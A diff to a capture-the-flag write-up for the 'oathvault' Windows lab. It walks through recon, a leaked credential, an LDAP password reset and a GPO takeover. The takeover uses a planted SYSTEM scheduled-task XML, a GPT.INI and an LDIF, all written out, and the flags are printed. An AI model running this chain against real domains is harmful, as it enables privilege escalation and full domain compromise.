@@ -1,10 +1,25 @@
 ## The box
 
-oathvault is a medium Windows machine, a small domain with a webmail server on port 10000 and a domain controller behind it. The chain is a credential leak from an inbox, a delegated password reset, and a full GPO takeover through SYSVOL. This is the cleanest active directory attack path in the competition.
+oathvault is a medium Windows machine, a small domain with a webmail server on port 10000 and a domain controller behind it. The chain is a credential leak from an inbox, a delegated password reset, and a full GPO takeover through SYSVOL. This is the cleanest active directory attack path in the competition. 50 points, both flags.
+
+## Recon
+
+```bash
+$ nmap -Pn -p- --min-rate 2000 -T4 10.10.112.28
+PORT     STATE SERVICE
+53/tcp   open  domain
+80/tcp   open  http
+88/tcp   open  kerberos-sec
+135/tcp  open  msrpc
+389/tcp  open  ldap
+445/tcp  open  microsoft-ds
+5985/tcp open  wsman
+10000/tcp open snet-sensor-mgmt
+```
 
 ## Webmail and the first account
 
-Usermin webmail on port 10000 takes domain accounts. The administrator account on the webmail box has a guessable password for the lab, and the inbox there contains the handover mail every admin writes before going on leave. It leaks the support account:
+Usermin webmail on port 10000 takes domain accounts. The administrator account on the webmail box has a guessable password for the lab, admin / Oathvault, and the inbox there contains the handover mail every admin writes before going on leave. It leaks the support account:
 
 ```bash
 mira.owusu / Mira-Cache-2026!
@@ -29,15 +44,85 @@ BloodHound from mira shows a single useful edge: mira is in Helpdesk, and Helpde
 $ nxc winrm 10.10.112.28 -u mira.owusu -p 'Mira-Cache-2026!' -X \
   "(New-Object DirectoryServices.DirectorySearcher('(sAMAccountName=svc_policy)')).FindOne() \
    .GetDirectoryEntry().Invoke('SetPassword','SvcPol-Wulf#2026!')"
+$ nxc smb 10.10.112.28 -u svc_policy -p 'SvcPol-Wulf#2026!'
+SMB 10.10.112.28 445 DC01 [+] oathvault.ulfr\svc_policy:SvcPol-Wulf#2026!
 ```
 
 ## Policy Operators, GPO takeover
 
-svc_policy is in Policy-Operators, and that group has GenericWrite on the GPO linked to the Domain Controllers OU. Editing a GPO through SYSVOL plus LDAP is the whole attack. ScheduledTasks.xml registers an ImmediateTaskV2 that runs as SYSTEM. The LDAP modify bumps the GPO version in gPTINI terms and registers the Scheduled Tasks client side extension in gPCMachineExtensionNames, so the DC actually processes the task on policy refresh. Then force the refresh as mira:
+svc_policy is in Policy-Operators, and that group has GenericWrite on the GPO linked to the Domain Controllers OU. Editing a GPO through SYSVOL plus LDAP is the whole attack. The planted ScheduledTasks.xml registers an ImmediateTaskV2 that runs as SYSTEM:
+
+```bash
+<?xml version="1.0" encoding="utf-16"?>
+<ScheduledTasks clsid="{CC63F200-7309-4ba0-B154-A71CD118DBCC}">
+<ImmediateTaskV2 clsid="{9756B581-76EC-4169-9AFC-0CA8D43ADB5F}" name="svcpol" image="0"
+  changed="2026-12-13 00:00:00" uid="{11111111-2222-3333-4444-555555555555}"
+  userContext="0" removePolicy="0">
+<Properties action="C" name="svcpol" runAs="NT AUTHORITY\SYSTEM" logonType="S4U">
+<Task version="1.3">
+<RegistrationInfo><Author>NT AUTHORITY\SYSTEM</Author>
+<Description>x</Description></RegistrationInfo>
+<Principals><Principal id="Author">
+<UserId>NT AUTHORITY\SYSTEM</UserId>
+<RunLevel>HighestAvailable</RunLevel><LogonType>S4U</LogonType>
+</Principal></Principals>
+<Settings>
+<MultipleInstancesPolicy>IgnoreNew</MultipleInstancesPolicy>
+<DisallowStartIfOnBatteries>false</DisallowStartIfOnBatteries>
+<StopIfGoingOnBatteries>false</StopIfGoingOnBatteries>
+<AllowHardTerminate>true</AllowHardTerminate>
+<StartWhenAvailable>true</StartWhenAvailable>
+<RunOnlyIfNetworkAvailable>false</RunOnlyIfNetworkAvailable>
+<AllowStartOnDemand>true</AllowStartOnDemand>
+<Enabled>true</Enabled><Hidden>false</Hidden>
+<RunOnlyIfIdle>false</RunOnlyIfIdle><WakeToRun>false</WakeToRun>
+<ExecutionTimeLimit>PT72H</ExecutionTimeLimit><Priority>7</Priority>
+</Settings>
+<Actions Context="Author"><Exec><Command>cmd.exe</Command>
+<Arguments>/c whoami &gt; \\oathvault.ulfr\SYSVOL\oathvault.ulfr\Policies\
+{15ACD939-B1FA-4223-9284-EC95A8932E44}\Machine\out_flag1.txt 2&gt;&amp;1 &amp;
+type C:\Users\Administrator\Desktop\root.txt &gt;&gt; \\oathvault.ulfr\SYSVOL\oathvault.ulfr\Policies\
+{15ACD939-B1FA-4223-9284-EC95A8932E44}\Machine\out_flag1.txt 2&gt;&amp;1</Arguments>
+</Exec></Actions>
+<Triggers><TimeTrigger>
+<StartBoundary>%LocalTimeXmlEx%</StartBoundary>
+<EndBoundary>%LocalTimeXmlEx%</EndBoundary>
+<Enabled>true</Enabled></TimeTrigger></Triggers>
+</Task>
+</Properties></ImmediateTaskV2>
+</ScheduledTasks>
+```
+
+The supporting files: a minimal GPT.INI at the GPO root, and the LDAP modify that bumps the GPO version and registers the Scheduled Tasks client side extension:
+
+```bash
+[General]
+Version=131082
+```
+
+```bash
+dn: CN={15ACD939-B1FA-4223-9284-EC95A8932E44},CN=Policies,CN=System,DC=oathvault,DC=ulfr
+changetype: modify
+replace: versionNumber
+versionNumber: 131082
+-
+replace: gPCMachineExtensionNames
+gPCMachineExtensionNames:: W3tBQURDRUQ2NC03NDZDLTQ2MzMtQTk3Qy1ENjEzNDkwNDY1Mjd9e0NBQjU0NTUyLURFRUEtNDY5MS04MTdFLUVENEE0RDFBRkM3Mn1d
+```
+
+The base64 decodes to the canonical extension pair, Scheduled Tasks CSE first:
+
+```bash
+[{AADCED64-746C-4633-A97C-D61349046527}{CAB54552-DEEA-4691-817E-ED4A4D1AFC72}]
+```
+
+Plant the XML in the GPO's Machine\Preferences\ScheduledTasks directory, drop the GPT.INI at the GPO root, apply the LDAP modify, then force the refresh as mira:
 
 ```bash
 $ smbclient //10.10.112.28/SYSVOL -U svc_policy \
-  -c 'cd oathvault.ulfr\Policies\{15ACD939-...}\Machine; put ScheduledTasks.xml; put GPT.INI'
+  -c 'cd oathvault.ulfr\Policies\{15ACD939-...}\Machine\Preferences\ScheduledTasks; put ScheduledTasks.xml'
+$ smbclient //10.10.112.28/SYSVOL -U svc_policy \
+  -c 'cd oathvault.ulfr\Policies\{15ACD939-...}; put GPT.INI'
 $ ldapmodify -x -H ldap://10.10.112.28 -D svc_policy@oathvault.ulfr -w '...' -f mod.ldif
 modifying entry "CN={15ACD939-...},CN=Policies,CN=System,DC=oathvault,DC=ulfr"
 $ nxc winrm 10.10.112.28 -u mira.owusu -X 'gpupdate /force'
@@ -52,4 +137,17 @@ nestcon{Root_f75eb6a5c4851355}
 
 ![the full GPO chain: password reset, SYSVOL plant, gpupdate, SYSTEM output](images/oathvault/oathvault_terminal.png)
 
-Three details made this reliable: use an ImmediateTaskV2 with the {9756B581-76EC-4169-9AFC-0CA8D43ADB5F} clsid for the task element, keep %LocalTimeXmlEx% in the trigger boundaries so the CSE resolves the task to now, and bump GPT.INI version and the LDAP versionNumber together, or the DC decides nothing changed and skips your edit.
+## Flags and the three details that mattered
+
+```bash
+user  nestcon{user_4f1a8251849618ab}
+root  nestcon{Root_f75eb6a5c4851355}
+```
+
+Three details made this reliable: use an ImmediateTaskV2 with the {9756B581-76EC-4169-9AFC-0CA8D43ADB5F} clsid for the task element, keep %LocalTimeXmlEx% in the trigger boundaries so the CSE resolves the task to now, and bump GPT.INI version and the LDAP versionNumber together, or the DC decides nothing changed and skips your edit. The XML file itself must be UTF-16 with the matching declaration.
+
+## Custom PoCs used in this writeup
+
+- [poc/oathvault/GPT.INI](poc/oathvault/GPT.INI)
+- [poc/oathvault/ScheduledTasks.xml](poc/oathvault/ScheduledTasks.xml)
+- [poc/oathvault/mod.ldif](poc/oathvault/mod.ldif)
